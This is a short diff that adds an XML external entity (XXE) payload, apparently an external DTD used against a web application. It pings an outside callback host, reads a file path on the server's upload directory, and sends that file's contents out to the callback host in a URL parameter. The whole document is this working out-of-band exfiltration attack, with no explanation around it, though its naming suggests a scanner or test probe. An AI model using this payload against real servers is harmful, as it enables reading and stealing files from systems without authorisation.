@@ -1,0 +1,6 @@
+<!ENTITY % b SYSTEM "http://zai6.callback.red/i027-xxe-rels-beacon-71b37229">
+%b;
+<!ENTITY % missing SYSTEM "file:///D:/ezwebapp/webapps/defaultroot/upload/i027fc/i027fc-missing-71b37229.txt">
+<!ENTITY % em "<!ENTITY &#x25; xm SYSTEM 'http://zai6.callback.red/i027-xxe-rels-missing-71b37229?d=%missing;'>">
+%em;
+%xm;
